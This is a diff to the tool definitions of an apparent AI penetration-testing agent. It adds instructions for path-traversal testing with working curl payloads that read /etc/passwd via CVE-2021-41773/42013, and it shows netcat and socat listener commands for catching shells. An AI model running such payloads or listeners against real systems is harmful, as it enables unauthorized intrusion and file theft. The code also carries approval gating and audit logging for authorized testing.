@@ -28,6 +28,15 @@ Use this for:
   - Network utilities: "ping -c 2 172.30.0.11", "dig target.local"
   - Any command in the allowlist that doesn't have a dedicated tool
 
+PATH TRAVERSAL / LFI — MANDATORY:
+ALWAYS add --path-as-is when testing path traversal with curl.
+Without it curl normalizes /.%2e/ before sending — the server sees a clean path and returns 404
+even when the vulnerability exists.
+  WRONG:   curl -s "http://target/cgi-bin/.%2e/.%2e/etc/passwd"
+  CORRECT: curl -s --path-as-is "http://target/cgi-bin/.%2e/.%2e/etc/passwd"
+  CORRECT: curl -s --path-as-is "http://target/icons/.%2e%2e/.%2e%2e/.%2e%2e/etc/passwd"
+This applies to ALL path traversal CVEs: CVE-2021-41773, CVE-2021-42013, Drupalgeddon, any LFI.
+
 CRITICAL RULES FOR EXPLOITS & SCRIPTS:
 - If you are going to run a script that performs an exploit (e.g., from ExploitDB like /usr/share/exploitdb/...), MUST set isExploit to true and provide an approvalId.
 - ALWAYS analyze its source code FIRST (using "cat <filepath>") to understand its exact requirements, parameters, and flags before exploiting.
@@ -39,7 +48,7 @@ when available, as they provide parsed output.`,
   parameters: z.object({
     command: z.string().describe('Shell command to execute'),
     timeout: z.number().optional().describe('Timeout in seconds (default 60)'), 
-    campaignId: z.string().optional().describe('Current campaign ID'),
+    campaignId: z.string().optional().describe('Campaign UUID from your task prompt. Copy it exactly — never invent one.'),
     isExploit: z.boolean().optional().describe('Set to true if this command is executing an exploit. Defaults to false.'),
     approvalId: z.string().optional().describe('The UUID of the approved request from your database (REQUIRED if isExploit is true).'),
   }),
@@ -90,9 +99,12 @@ when available, as they provide parsed output.`,
       campaignId,
     )
 
+    // Truncate stdout to avoid bloating agent context — full output is in audit log
+    const MAX_STDOUT = 4000
+    const truncated = result.stdout.length > MAX_STDOUT
     return {
-      stdout: result.stdout,
-      stderr: result.stderr,
+      stdout: truncated ? result.stdout.slice(0, MAX_STDOUT) + `\n...[truncated — ${result.stdout.length - MAX_STDOUT} more bytes in audit log]` : result.stdout,
+      stderr: result.stderr.slice(0, 1000),
       returncode: result.returncode,
       timedOut: result.timedOut,
     }
@@ -118,7 +130,7 @@ and kill_listener to stop it when done.
 LHOST for your listener is auto-detected — use get_local_ip to see it.`,
   parameters: z.object({
     command: z.string().describe('Listener command, e.g. "nc -lvnp 4444" or "socat TCP-LISTEN:4444,reuseaddr,fork STDOUT"'),
-    campaignId: z.string().optional().describe('Current campaign ID'),
+    campaignId: z.string().optional().describe('Campaign UUID from your task prompt. Copy it exactly — never invent one.'),
   }),
   execute: async ({ command, campaignId }) => {
     const start = Date.now()
